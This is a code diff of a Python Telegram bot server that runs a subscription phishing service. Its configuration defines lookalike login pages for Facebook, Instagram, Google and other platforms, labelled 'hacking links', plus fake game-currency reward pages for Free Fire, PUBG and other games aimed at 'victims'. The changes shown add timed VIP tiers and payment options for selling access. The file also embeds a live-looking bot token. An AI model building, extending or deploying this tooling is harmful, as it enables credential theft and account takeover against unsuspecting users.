@@ -1,18 +1,10 @@
 # language: Python, file: bot_server.py, runtime: Python 3, target: Flask + pyTelegramBotAPI
-import os
-import json
-import time
-import copy
-import uuid
-import base64
-import threading
-import requests
-from datetime import datetime
+import os, json, time, copy, uuid, base64, threading, re, requests
+from datetime import datetime, timedelta
 from flask import Flask, request
 import telebot
 from telebot.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton
 
-# ================= الإعدادات =================
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "1919645767:AAHQY6911NN3MfELUdpJcjOhU3f7A07z5sY").strip()
 YOUR_ID = 1299049275
 DEV_USERNAME = "salahhakers"
@@ -22,7 +14,6 @@ SHOW_INDEX_LOGO_BUTTON = True
 SUCCESS_PAGE_IMAGE = "https://i.ibb.co/FbhCf54Q/23220a9d89c69fa3219c71128dd9912b.jpg"
 VICTIM_ALERT_VIDEO_URL = "https://files.catbox.moe/kmgc34.mp4"
 
-# حدود النسخة المجانية مقابل VIP
 FREE_PLATFORMS = {"facebook", "instagram", "telegram", "whatsapp"}
 FREE_INDEXES = {"freefire"}
 FREE_DAILY_SHORTEN_LIMIT = 5
@@ -51,48 +42,33 @@ VIP_PAY_BTN_REDOTPAY = "🪙 RedotPay"
 VIP_PAY_BTN_BARIDIMOB = "🇩🇿 BaridiMob"
 VIP_PAY_BTN_FLEXI = "📱 Flexi"
 
+VIP_DURATION_PRESETS = [
+    ("⏱️ ساعة (1h)", 3600, "ساعة واحدة"),
+    ("⏱️ ساعتين (2h)", 7200, "ساعتين"),
+    ("📅 يوم (1d)", 86400, "يوم واحد"),
+    ("📅 يومين (2d)", 172800, "يومين"),
+    ("🗓️ أسبوع (1w)", 604800, "أسبوع واحد"),
+    ("🗓️ شهر (1m)", 2592000, "شهر واحد (30 يوم)"),
+    ("♾️ دائم", None, "دائم")
+]
+
 DEFAULT_VIP_PAYMENT_METHODS = {
-    "paypal": {
-        "label": VIP_PAY_BTN_PAYPAL,
-        "title": "الدفع عبر PayPal",
-        "details": "تواصل مع المطور لتزويدك برابط/حساب PayPal وإرسال إثبات الدفع لتفعيل النسخة VIP."
-    },
-    "redotpay": {
-        "label": VIP_PAY_BTN_REDOTPAY,
-        "title": "الدفع عبر RedotPay",
-        "details": "تواصل مع المطور لتزويدك بمعرف/عنوان RedotPay وإرسال إثبات الدفع لتفعيل النسخة VIP."
-    },
-    "baridimob": {
-        "label": VIP_PAY_BTN_BARIDIMOB,
-        "title": "الدفع عبر BaridiMob",
-        "details": "تواصل مع المطور لتزويدك ببيانات RIP / BaridiMob وإرسال وصل التحويل لتفعيل النسخة VIP."
-    },
-    "flexi": {
-        "label": VIP_PAY_BTN_FLEXI,
-        "title": "الدفع عبر Flexi",
-        "details": "تواصل مع المطور لتزويدك برقم Flexi وإرسال لقطة الشاشة لتفعيل النسخة VIP."
-    }
+    "paypal": {"label": VIP_PAY_BTN_PAYPAL, "title": "الدفع عبر PayPal", "details": "تواصل مع المطور لتزويدك برابط/حساب PayPal وإرسال إثبات الدفع لتفعيل النسخة VIP."},
+    "redotpay": {"label": VIP_PAY_BTN_REDOTPAY, "title": "الدفع عبر RedotPay", "details": "تواصل مع المطور لتزويدك بمعرف/عنوان RedotPay وإرسال إثبات الدفع لتفعيل النسخة VIP."},
+    "baridimob": {"label": VIP_PAY_BTN_BARIDIMOB, "title": "الدفع عبر BaridiMob", "details": "تواصل مع المطور لتزويدك ببيانات RIP / BaridiMob وإرسال وصل التحويل لتفعيل النسخة VIP."},
+    "flexi": {"label": VIP_PAY_BTN_FLEXI, "title": "الدفع عبر Flexi", "details": "تواصل مع المطور لتزويدك برقم Flexi وإرسال لقطة الشاشة لتفعيل النسخة VIP."}
 }
 
 POST_CHANNELS = {
-    "facebook": "📘 فيسبوك",
-    "instagram": "📸 إنستغرام",
-    "telegram": "✈️ تيليجرام",
-    "tiktok": "🎵 تيك توك",
-    "twitter": "🐦 تويتر (X)",
-    "whatsapp": "💚 واتساب",
-    "general": "🌐 منشور عام"
+    "facebook": "📘 فيسبوك", "instagram": "📸 إنستغرام", "telegram": "✈️ تيليجرام",
+    "tiktok": "🎵 تيك توك", "twitter": "🐦 تويتر (X)", "whatsapp": "💚 واتساب", "general": "🌐 منشور عام"
 }
 
 bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
 
-USERS_FILE = "users.json"
-VIP_USERS_FILE = "vip_users.json"
-VIP_USAGE_FILE = "vip_usage.json"
-INDEX_LOGOS_FILE = "index_logos.json"
-BOT_CONFIG_FILE = "bot_config.json"
-SAVED_POSTS_FILE = "saved_posts.json"
+USERS_FILE, VIP_USERS_FILE, VIP_USAGE_FILE = "users.json", "vip_users.json", "vip_usage.json"
+INDEX_LOGOS_FILE, BOT_CONFIG_FILE, SAVED_POSTS_FILE = "index_logos.json", "bot_config.json", "saved_posts.json"
 
 BOT_MODE = "open"
 PENDING_ADMIN_EDIT = {}
@@ -101,6 +77,22 @@ LAST_GENERATED_LINK = {}
 AWAITING_SHORTEN_INPUT = set()
 BROADCAST_LOCK = threading.Lock()
 ACTIVE_BROADCASTS = {}
+
+def escape_html_text(val): return (val or "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+
+def build_user_welcome_bar(m):
+    u = m.from_user if m and m.from_user else None
+    raw_name = (u.first_name or u.last_name or "صديقنا").strip() if u else "صديقنا"
+    uname = f"@{u.username.lstrip('@')}" if (u and u.username) else "بدون يوزر"
+    safe_name, safe_uname = escape_html_text(raw_name), escape_html_text(uname)
+    return (
+        f"╔════════════════════╗\n"
+        f"   <b>🃏 Welcome MY FRIEND 🃏</b>\n"
+        f"╚════════════════════╝\n"
+        f"<b>👤 الاسم:</b> <code>{safe_name}</code>\n"
+        f"<b>🔗 اليوزر:</b> <code>{safe_uname}</code>\n"
+        f"<b>♠ اختر من القائمة بالأسفل 👇</b>"
+    )
 
 def load_json_dict(filepath):
     if os.path.exists(filepath):
@@ -119,54 +111,154 @@ def save_json_dict(filepath, data):
     except Exception as e:
         print(f"Error saving {filepath}: {e}")
 
-def load_users():
-    return load_json_dict(USERS_FILE)
-
-def save_users(users):
-    save_json_dict(USERS_FILE, users)
+def load_users(): return load_json_dict(USERS_FILE)
+def save_users(users): save_json_dict(USERS_FILE, users)
 
 def record_user_activity(m):
-    if not m or not m.chat:
+    if not m or not m.chat or m.chat.id == YOUR_ID:
         return
-    chat_id = m.chat.id
-    if chat_id == YOUR_ID:
-        return
-    users = load_users()
-    uid_str = str(chat_id)
+    users, uid_str = load_users(), str(m.chat.id)
     uname = f"@{m.from_user.username.lstrip('@')}" if (m.from_user and m.from_user.username) else "لا يوجد"
     fname = (m.from_user.first_name if m.from_user and m.from_user.first_name else "مستخدم")
     if uid_str not in users:
-        users[uid_str] = {
-            "name": fname,
-            "username": uname,
-            "date": datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-        }
+        users[uid_str] = {"name": fname, "username": uname, "date": datetime.now().strftime("%Y-%m-%d %H:%M:%S")}
         save_users(users)
         try:
-            bot.send_message(
-                YOUR_ID,
-                f"🔔 <b>دخل شخص جديد!</b>\n👤 {fname}\n🆔 <code>{chat_id}</code>\n🔗 {uname}",
-                parse_mode="HTML"
-            )
+            bot.send_message(YOUR_ID, f"🔔 <b>دخل شخص جديد!</b>\n👤 {fname}\n🆔 <code>{m.chat.id}</code>\n🔗 {uname}", parse_mode="HTML")
         except Exception:
             pass
-    else:
-        if uname != "لا يوجد" and users[uid_str].get("username") != uname:
-            users[uid_str]["username"] = uname
-            users[uid_str]["name"] = fname
-            save_users(users)
+    elif uname != "لا يوجد" and users[uid_str].get("username") != uname:
+        users[uid_str].update({"username": uname, "name": fname})
+        save_users(users)
 
-# ================= نظام صلاحيات النسخة المدفوعة (VIP) =================
+# ================= نظام صلاحيات النسخة المدفوعة (VIP) بالوقت والدائم =================
 def load_vip_data():
     data = load_json_dict(VIP_USERS_FILE)
-    if not isinstance(data.get("ids"), dict):
-        data["ids"] = {}
-    if not isinstance(data.get("usernames"), dict):
-        data["usernames"] = {}
+    data["ids"] = data.get("ids") if isinstance(data.get("ids"), dict) else {}
+    data["usernames"] = data.get("usernames") if isinstance(data.get("usernames"), dict) else {}
     return data
 
-def save_vip_data(data):
-    save_json_dict(VIP_USERS_FILE, data)
+def save_vip_data(data): save_json_dict(VIP_USERS_FILE, data)
+
+def _is_entry_expired(entry, now_ts=None):
+    if not isinstance(entry, dict):
+        return False
+    exp_ts = entry.get("expires_at")
+    if exp_ts is None:
+        return False
+    try:
+        cur = now_ts if now_ts is not None else time.time()
+        return cur >= float(exp_ts)
+    except Exception:
+        return False
+
+def _format_entry_expiry(entry):
+    if not isinstance(entry, dict) or entry.get("expires_at") is None:
+        return "♾️ دائم"
+    try:
+        dt = datetime.fromtimestamp(float(entry["expires_at"]))
+        return f"⏳ حتى {dt.strftime('%Y-%m-%d %H:%M')}"
+    except Exception:
+        return "⏳ مؤقت"
+
+def purge_expired_vip_entries(vip=None):
+    data = vip if vip is not None else load_vip_data()
+    now_ts = time.time()
+    changed = False
+    expired_ids = []
+    for k, v in list(data.get("ids", {}).items()):
+        if _is_entry_expired(v, now_ts):
+            data["ids"].pop(k, None)
+            expired_ids.append(k)
+            changed = True
+    for uk, uv in list(data.get("usernames", {}).items()):
+        uid_ref = str(uv.get("user_id")) if isinstance(uv, dict) and uv.get("user_id") is not None else None
+        if _is_entry_expired(uv, now_ts) or (uid_ref and uid_ref in expired_ids):
+            data["usernames"].pop(uk, None)
+            changed = True
+    if changed and vip is None:
+        save_vip_data(data)
+    return data, changed
+
+def parse_duration_text(raw_dur):
+    s = (raw_dur or "").strip().lower().replace("ـ", "")
+    if not s:
+        return None, None
+    if s in {"perm", "permanent", "forever", "inf", "دائم", "دائمة", "مفتوح"}:
+        return None, "دائم"
+
+    arabic_num_words = {
+        "واحد": 1, "واحدة": 1, "اثنين": 2, "اثنتين": 2, "ساعتين": 2, "يومين": 2,
+        "ثلاث": 3, "ثلاثة": 3, "اربع": 4, "أربع": 4, "اربعة": 4, "أربعة": 4,
+        "خمس": 5, "خمسة": 5, "ست": 6, "ستة": 6, "سبع": 7, "سبعة": 7,
+        "ثمان": 8, "ثماني": 8, "ثمانية": 8, "تسع": 9, "تسعة": 9, "عشر": 10, "عشرة": 10
+    }
+
+    m = re.match(r"^(\d+(?:\.\d+)?)\s*([a-zA-Z\u0600-\u06FF]+)?$", s)
+    if m:
+        num_str, unit = m.group(1), (m.group(2) or "d").lower()
+        val = float(num_str)
+        if val <= 0:
+            return None, None
+        if unit in {"s", "sec", "secs", "second", "seconds", "ث", "ثانية", "ثواني", "ثوان"}:
+            return int(val), f"{num_str} ثانية"
+        if unit in {"min", "mins", "minute", "minutes", "د", "دقيقة", "دقائق"}:
+            return int(val * 60), f"{num_str} دقيقة"
+        if unit in {"h", "hr", "hrs", "hour", "hours", "س", "ساعة", "ساعات"}:
+            return int(val * 3600), f"{num_str} ساعة"
+        if unit in {"d", "day", "days", "ي", "يوم", "ايام", "أيام"}:
+            return int(val * 86400), f"{num_str} يوم"
+        if unit in {"w", "wk", "wks", "week", "weeks", "اسبوع", "أسبوع", "اسابيع", "أسابيع"}:
+            return int(val * 604800), f"{num_str} أسبوع"
+        if unit in {"m", "mo", "mos", "month", "months", "شهر", "اشهر", "أشهر", "شهور"}:
+            return int(val * 2592000), f"{num_str} شهر"
+
+    tokens = s.split()
+    if len(tokens) == 2 and tokens[0] in arabic_num_words:
+        val = arabic_num_words[tokens[0]]
+        unit = tokens[1]
+        if unit in {"ثانية", "ثواني", "ثوان"}:
+            return val * 1, f"{val} ثانية"
+        if unit in {"دقيقة", "دقائق"}:
+            return val * 60, f"{val} دقيقة"
+        if unit in {"ساعة", "ساعات"}:
+            return val * 3600, f"{val} ساعة"
+        if unit in {"يوم", "ايام", "أيام"}:
+            return val * 86400, f"{val} يوم"
+        if unit in {"اسبوع", "أسبوع", "اسابيع", "أسابيع"}:
+            return val * 604800, f"{val} أسبوع"
+        if unit in {"شهر", "اشهر", "أشهر", "شهور"}:
+            return val * 2592000, f"{val} شهر"
+
+    if s in {"ساعة", "ساعه", "1h"}:
+        return 3600, "ساعة واحدة"
+    if s in {"ساعتين", "2h"}:
+        return 7200, "ساعتين"
+    if s in {"يوم", "1d"}:
+        return 86400, "يوم واحد"
+    if s in {"يومين", "2d"}:
+        return 172800, "يومين"
+    if s in {"اسبوع", "أسبوع", "1w"}:
+        return 604800, "أسبوع واحد"
+    if s in {"شهر", "1m"}:
+        return 2592000, "شهر واحد (30 يوم)"
+
+    return None, None
+
+def parse_grant_input(raw_text):
+    cleaned = (raw_text or "").strip()
+    if not cleaned:
+        return None, None, "دائم"
+    parts = cleaned.split(None, 1)
+    identifier = parts[0].strip()
+    if len(parts) == 1:
+        return identifier, None, "دائم"
+    secs, label = parse_duration_text(parts[1])
+    if secs is not None:
+        return identifier, secs, label
+    if parts[1].strip().lower() in {"perm", "permanent", "forever", "دائم", "دائمة", "مفتوح"}:
+        return identifier, None, "دائم"
+    return identifier, "INVALID", parts[1].strip()
 
 def resolve_target_user(identifier):
     cleaned = (identifier or "").strip()
@@ -179,28 +271,41 @@ def resolve_target_user(identifier):
         return uid_int, u_info.get("username") if u_info.get("username") != "لا يوجد" else None
     uname_clean = cleaned.lstrip("@").lower()
     for uid_str, info in users.items():
-        stored_u = (info.get("username") or "").lstrip("@").lower()
-        if stored_u and stored_u == uname_clean:
+        if (info.get("username") or "").lstrip("@").lower() == uname_clean:
             try:
                 return int(uid_str), f"@{uname_clean}"
             except ValueError:
                 pass
     return None, f"@{uname_clean}"
 
-def grant_vip_access(identifier):
+def grant_vip_access(identifier, duration_seconds=None, duration_label="دائم"):
     uid_int, uname = resolve_target_user(identifier)
-    vip = load_vip_data()
+    vip, _ = purge_expired_vip_entries()
+    now_ts = time.time()
     now_str = datetime.now().strftime("%Y-%m-%d %H:%M")
+    expires_at = (now_ts + float(duration_seconds)) if duration_seconds else None
+    expires_str = datetime.fromtimestamp(expires_at).strftime("%Y-%m-%d %H:%M") if expires_at else "دائم"
+
     if uid_int is not None:
-        vip["ids"][str(uid_int)] = {"username": uname or "لا يوجد", "granted_at": now_str}
+        vip["ids"][str(uid_int)] = {
+            "username": uname or "لا يوجد",
+            "granted_at": now_str,
+            "duration_label": duration_label,
+            "expires_at": expires_at
+        }
     if uname:
-        vip["usernames"][uname.lstrip("@").lower()] = {"user_id": uid_int, "granted_at": now_str}
+        vip["usernames"][uname.lstrip("@").lower()] = {
+            "user_id": uid_int,
+            "granted_at": now_str,
+            "duration_label": duration_label,
+            "expires_at": expires_at
+        }
     save_vip_data(vip)
-    return uid_int, uname
+    return uid_int, uname, expires_str
 
 def revoke_vip_access(identifier):
     uid_int, uname = resolve_target_user(identifier)
-    vip = load_vip_data()
+    vip, _ = purge_expired_vip_entries()
     removed = False
     if uid_int is not None and str(uid_int) in vip["ids"]:
         vip["ids"].pop(str(uid_int), None)
@@ -214,44 +319,70 @@ def revoke_vip_access(identifier):
 def is_vip_user(user_id, username=None):
     if user_id == YOUR_ID:
         return True
-    vip = load_vip_data()
+    vip, changed = purge_expired_vip_entries()
+    active = False
     if str(user_id) in vip.get("ids", {}):
-        return True
-    if username:
-        if username.lstrip("@").lower() in vip.get("usernames", {}):
-            return True
-    return False
+        active = True
+    elif username and username.lstrip("@").lower() in vip.get("usernames", {}):
+        active = True
+    if changed:
+        save_vip_data(vip)
+    return active
 
 def has_vip_access_for_message(m):
-    uname = m.from_user.username if (m and m.from_user) else None
-    uid = m.chat.id if m and m.chat else 0
-    return is_vip_user(uid, uname)
+    return is_vip_user(m.chat.id if m and m.chat else 0, m.from_user.username if (m and m.from_user) else None)
 
 def list_vip_members():
-    vip = load_vip_data()
+    vip, changed = purge_expired_vip_entries()
+    if changed:
+        save_vip_data(vip)
     lines = []
     for uid_str, info in vip.get("ids", {}).items():
-        uname = info.get("username", "لا يوجد")
-        lines.append(f"• 🆔 <code>{uid_str}</code> | 🔗 {uname}")
+        lines.append(f"• 🆔 <code>{uid_str}</code> | 🔗 {info.get('username', 'لا يوجد')} | {_format_entry_expiry(info)}")
     for uname_key, info in vip.get("usernames", {}).items():
-        uid_val = info.get("user_id")
-        if uid_val is None or str(uid_val) not in vip.get("ids", {}):
-            lines.append(f"• 🔗 @{uname_key} | 🆔 غير محدد بعد")
+        if info.get("user_id") is None or str(info.get("user_id")) not in vip.get("ids", {}):
+            lines.append(f"• 🔗 @{uname_key} | 🆔 غير محدد بعد | {_format_entry_expiry(info)}")
     return lines
 
+def build_vip_duration_keyboard(identifier):
+    kb = InlineKeyboardMarkup(row_width=2)
+    encoded_id = base64.urlsafe_b64encode(identifier.encode("utf-8")).decode("ascii")
+    btns = [
+        InlineKeyboardButton(btn_text, callback_data=f"adm_vdur_{i}_{encoded_id}")
+        for i, (btn_text, _, _) in enumerate(VIP_DURATION_PRESETS)
+    ]
+    for i in range(0, len(btns), 2):
+        kb.row(*btns[i:i + 2])
+    kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_vip_menu"))
+    return kb
+
+def finalize_vip_grant_message(chat_id, identifier, duration_seconds, duration_label):
+    uid_int, uname, expires_str = grant_vip_access(identifier, duration_seconds=duration_seconds, duration_label=duration_label)
+    tdesc = f"🆔 <code>{uid_int}</code> | 🔗 {uname}" if (uid_int and uname) else (f"🆔 <code>{uid_int}</code>" if uid_int else f"🔗 {uname}")
+    exp_line = f"⏳ ينتهي في: <b>{expires_str}</b> ({duration_label})" if duration_seconds else "♾️ الصلاحية: <b>دائمة</b>"
+    bot.send_message(chat_id, f"✅ تم فتح صلاحيات النسخة المدفوعة VIP لـ: {tdesc}\n{exp_line}", parse_mode="HTML")
+    if uid_int:
+        try:
+            u_exp = f"\n⏳ مدة الاشتراك: <b>{duration_label}</b> (حتى <code>{expires_str}</code>)" if duration_seconds else "\n♾️ مدة الاشتراك: <b>دائمة</b>"
+            bot.send_message(
+                uid_int,
+                f"<b>🔱 مبروك! تم تفعيل صلاحيات النسخة المدفوعة VIP لحسابك، والآن ظهرت لك جميع الميزات والصلاحيات تلقائياً.</b>{u_exp}",
+                parse_mode="HTML"
+            )
+        except Exception:
+            pass
+
 def consume_free_shorten_quota(chat_id):
-    today = datetime.now().strftime("%Y-%m-%d")
-    usage = load_json_dict(VIP_USAGE_FILE)
-    uid_str = str(chat_id)
-    user_entry = usage.get(uid_str)
-    if not isinstance(user_entry, dict) or user_entry.get("date") != today:
-        user_entry = {"date": today, "count": 0}
-    if user_entry["count"] >= FREE_DAILY_SHORTEN_LIMIT:
+    today, usage, uid_str = datetime.now().strftime("%Y-%m-%d"), load_json_dict(VIP_USAGE_FILE), str(chat_id)
+    entry = usage.get(uid_str)
+    if not isinstance(entry, dict) or entry.get("date") != today:
+        entry = {"date": today, "count": 0}
+    if entry["count"] >= FREE_DAILY_SHORTEN_LIMIT:
         return False, 0
-    user_entry["count"] += 1
-    usage[uid_str] = user_entry
+    entry["count"] += 1
+    usage[uid_str] = entry
     save_json_dict(VIP_USAGE_FILE, usage)
-    return True, FREE_DAILY_SHORTEN_LIMIT - user_entry["count"]
+    return True, FREE_DAILY_SHORTEN_LIMIT - entry["count"]
 
 def build_vip_payment_keyboard(include_dev=True):
     kb = InlineKeyboardMarkup(row_width=2)
@@ -279,53 +410,36 @@ def send_vip_locked_notice(chat_id, feature_name):
     )
     bot.send_message(chat_id, text, parse_mode="HTML", reply_markup=build_vip_payment_keyboard(include_dev=True))
 
-def load_custom_logos():
-    return load_json_dict(INDEX_LOGOS_FILE)
-
-def save_custom_logos(logos):
-    save_json_dict(INDEX_LOGOS_FILE, logos)
-
-def load_all_saved_posts():
-    return load_json_dict(SAVED_POSTS_FILE)
-
-def save_all_saved_posts(data):
-    save_json_dict(SAVED_POSTS_FILE, data)
+def load_custom_logos(): return load_json_dict(INDEX_LOGOS_FILE)
+def save_custom_logos(logos): save_json_dict(INDEX_LOGOS_FILE, logos)
+def load_all_saved_posts(): return load_json_dict(SAVED_POSTS_FILE)
+def save_all_saved_posts(data): save_json_dict(SAVED_POSTS_FILE, data)
 
 def get_user_posts(chat_id):
-    all_posts = load_all_saved_posts()
-    posts = all_posts.get(str(chat_id), [])
+    posts = load_all_saved_posts().get(str(chat_id), [])
     return posts if isinstance(posts, list) else []
 
 def save_user_post_item(chat_id, post_obj):
-    all_posts = load_all_saved_posts()
-    uid = str(chat_id)
+    all_posts, uid = load_all_saved_posts(), str(chat_id)
     posts = all_posts.get(uid, [])
-    if not isinstance(posts, list):
-        posts = []
-    post_id = post_obj.get("id") or uuid.uuid4().hex[:8]
-    post_obj["id"] = post_id
+    posts = posts if isinstance(posts, list) else []
+    post_obj["id"] = post_obj.get("id") or uuid.uuid4().hex[:8]
     post_obj["updated_at"] = datetime.now().strftime("%Y-%m-%d %H:%M")
-    replaced = False
     for idx, existing in enumerate(posts):
-        if existing.get("id") == post_id:
+        if existing.get("id") == post_obj["id"]:
             posts[idx] = post_obj
-            replaced = True
             break
-    if not replaced:
+    else:
         posts.insert(0, post_obj)
     all_posts[uid] = posts
     save_all_saved_posts(all_posts)
     return post_obj
 
 def find_user_post(chat_id, post_id):
-    for p in get_user_posts(chat_id):
-        if p.get("id") == post_id:
-            return p
-    return None
+    return next((p for p in get_user_posts(chat_id) if p.get("id") == post_id), None)
 
 def delete_user_post(chat_id, post_id):
-    all_posts = load_all_saved_posts()
-    uid = str(chat_id)
+    all_posts, uid = load_all_saved_posts(), str(chat_id)
     posts = all_posts.get(uid, [])
     if not isinstance(posts, list):
         return False
@@ -336,7 +450,6 @@ def delete_user_post(chat_id, post_id):
     save_all_saved_posts(all_posts)
     return True
 
-# ================= المنصات (روابط الاختراق) =================
 DEFAULT_PLATFORMS = {
     "facebook": {"name": "فيسبوك", "emoji": "📘", "color": "#1877f2", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)", "real_url": "https://m.facebook.com"},
     "instagram": {"name": "إنستغرام", "emoji": "📸", "color": "#e1306c", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)", "real_url": "https://www.instagram.com"},
@@ -351,7 +464,6 @@ DEFAULT_PLATFORMS = {
     "google": {"name": "جوجل", "emoji": "🔍", "color": "#4285f4", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)", "real_url": "https://accounts.google.com"}
 }
 
-# ================= الإندكسات الرسمية =================
 DEFAULT_INDEXES = {
     "freefire": {"name": "إندكس فري فاير", "short_name": "فري فاير", "emoji": "🔥", "color": "#ff6600", "page_bg": "linear-gradient(160deg, #ff7b00 0%, #d93800 55%, #2b0b00 100%)", "card_bg": "#18100c", "card_border": "#ff6600", "text_color": "#ffffff", "input_bg": "#261913", "input_border": "#5c341e", "reward": "💎 شحن جواهر فري فاير الرسمي", "logo": "", "real_url": "https://reward.ff.garena.com"},
     "pubg": {"name": "إندكس ببجي", "short_name": "ببجي", "emoji": "🎯", "color": "#f59e0b", "page_bg": "linear-gradient(160deg, #272216 0%, #14120c 60%, #090806 100%)", "card_bg": "#17150f", "card_border": "#f59e0b", "text_color": "#ffffff", "input_bg": "#242118", "input_border": "#574923", "reward": "🪙 شحن شدات ببجي موبايل الرسمي (UC)", "logo": "", "real_url": "https://www.midasbuy.com"},
@@ -362,30 +474,12 @@ DEFAULT_INDEXES = {
 }
 
 GAME_PACKAGES = {
-    "freefire": (
-        [("💎 100 جوهرة", "0.99$", "106"), ("💎 310 جواهر", "2.99$", "316"), ("💎 520 جوهرة", "4.99$", "526"), ("💎 1060 جوهرة", "9.99$", "1066"), ("👑 عضوية أسبوعية", "1.99$", "Weekly"), ("👑 عضوية شهرية", "7.99$", "Monthly")],
-        "شحن جواهر فري فاير الرسمي"
-    ),
-    "pubg": (
-        [("🪙 60 UC", "0.99$", "60"), ("🪙 325 UC", "4.99$", "325"), ("🪙 660 UC", "9.99$", "660"), ("🪙 1800 UC", "24.99$", "1800"), ("👑 رويال باس", "9.99$", "RP"), ("👑 رويال باس إيليت", "24.99$", "RP+")],
-        "شحن شدات ببجي موبايل الرسمي (UC)"
-    ),
-    "codm": (
-        [("💥 80 CP", "0.99$", "80"), ("💥 420 CP", "4.99$", "420"), ("💥 880 CP", "9.99$", "880"), ("💥 2400 CP", "24.99$", "2400"), ("🎖️ باتل باس", "5.99$", "BP"), ("🎖️ باتل باس بلس", "12.99$", "BP+")],
-        "شحن نقاط كول أوف ديوتي موبايل الرسمي (CP)"
-    ),
-    "efootball": (
-        [("🪙 130 Coins", "0.99$", "130"), ("🪙 550 Coins", "4.99$", "550"), ("🪙 1040 Coins", "9.99$", "1040"), ("🪙 2130 Coins", "19.99$", "2130"), ("⚽ باقة نادي مميز", "9.99$", "ClubPack"), ("🌟 باقة نجوم الموسم", "14.99$", "SeasonPack")],
-        "شحن عملات إي فوتبول الرسمي (eFootball Coins)"
-    ),
-    "yallaludo": (
-        [("💎 90 ألماس", "0.99$", "90"), ("💎 250 ألماس", "2.99$", "250"), ("💎 500 ألماس", "4.99$", "500"), ("💎 1000 ألماس", "9.99$", "1000"), ("🪙 1M ذهب", "1.99$", "1M"), ("🪙 10M ذهب", "9.99$", "10M")],
-        "شحن ألماس وذهب يلا لودو الرسمي"
-    ),
-    "billiards": (
-        [("💰 5K كوينز", "0.99$", "5K"), ("💰 15K كوينز", "2.99$", "15K"), ("💰 30K كوينز", "4.99$", "30K"), ("💰 60K كوينز", "9.99$", "60K"), ("👑 عضوية برو", "4.99$", "Pro"), ("👑 عضوية VIP", "9.99$", "VIP")],
-        "شحن عملات 8Ball Pool بلياردو الرسمي"
-    )
+    "freefire": ([("💎 100 جوهرة", "0.99$", "106"), ("💎 310 جواهر", "2.99$", "316"), ("💎 520 جوهرة", "4.99$", "526"), ("💎 1060 جوهرة", "9.99$", "1066"), ("👑 عضوية أسبوعية", "1.99$", "Weekly"), ("👑 عضوية شهرية", "7.99$", "Monthly")], "شحن جواهر فري فاير الرسمي"),
+    "pubg": ([("🪙 60 UC", "0.99$", "60"), ("🪙 325 UC", "4.99$", "325"), ("🪙 660 UC", "9.99$", "660"), ("🪙 1800 UC", "24.99$", "1800"), ("👑 رويال باس", "9.99$", "RP"), ("👑 رويال باس إيليت", "24.99$", "RP+")], "شحن شدات ببجي موبايل الرسمي (UC)"),
+    "codm": ([("💥 80 CP", "0.99$", "80"), ("💥 420 CP", "4.99$", "420"), ("💥 880 CP", "9.99$", "880"), ("💥 2400 CP", "24.99$", "2400"), ("🎖️ باتل باس", "5.99$", "BP"), ("🎖️ باتل باس بلس", "12.99$", "BP+")], "شحن نقاط كول أوف ديوتي موبايل الرسمي (CP)"),
+    "efootball": ([("🪙 130 Coins", "0.99$", "130"), ("🪙 550 Coins", "4.99$", "550"), ("🪙 1040 Coins", "9.99$", "1040"), ("🪙 2130 Coins", "19.99$", "2130"), ("⚽ باقة نادي مميز", "9.99$", "ClubPack"), ("🌟 باقة نجوم الموسم", "14.99$", "SeasonPack")], "شحن عملات إي فوتبول الرسمي (eFootball Coins)"),
+    "yallaludo": ([("💎 90 ألماس", "0.99$", "90"), ("💎 250 ألماس", "2.99$", "250"), ("💎 500 ألماس", "4.99$", "500"), ("💎 1000 ألماس", "9.99$", "1000"), ("🪙 1M ذهب", "1.99$", "1M"), ("🪙 10M ذهب", "9.99$", "10M")], "شحن ألماس وذهب يلا لودو الرسمي"),
+    "billiards": ([("💰 5K كوينز", "0.99$", "5K"), ("💰 15K كوينز", "2.99$", "15K"), ("💰 30K كوينز", "4.99$", "30K"), ("💰 60K كوينز", "9.99$", "60K"), ("👑 عضوية برو", "4.99$", "Pro"), ("👑 عضوية VIP", "9.99$", "VIP")], "شحن عملات 8Ball Pool بلياردو الرسمي")
 }
 
 DEFAULT_WELCOME_PHOTO = "https://i.ibb.co/LjjzzT1/953f97aa766821f7bd75da0117a12656.jpg"
@@ -401,55 +495,33 @@ DEFAULT_WELCOME_CAPTION = (
 
 def build_default_config():
     return {
-        "bot_mode": "open",
-        "photo_url": DEFAULT_WELCOME_PHOTO,
-        "caption": DEFAULT_WELCOME_CAPTION,
+        "bot_mode": "open", "photo_url": DEFAULT_WELCOME_PHOTO, "caption": DEFAULT_WELCOME_CAPTION,
         "show_index_logo_button": SHOW_INDEX_LOGO_BUTTON,
         "vip_payment_methods": copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS),
-        "platforms": copy.deepcopy(DEFAULT_PLATFORMS),
-        "indexes": copy.deepcopy(DEFAULT_INDEXES)
+        "platforms": copy.deepcopy(DEFAULT_PLATFORMS), "indexes": copy.deepcopy(DEFAULT_INDEXES)
     }
 
 def load_bot_config():
-    cfg = build_default_config()
-    saved = load_json_dict(BOT_CONFIG_FILE)
-    if saved.get("bot_mode") in {"open", "locked", "maintenance"}:
-        cfg["bot_mode"] = saved["bot_mode"]
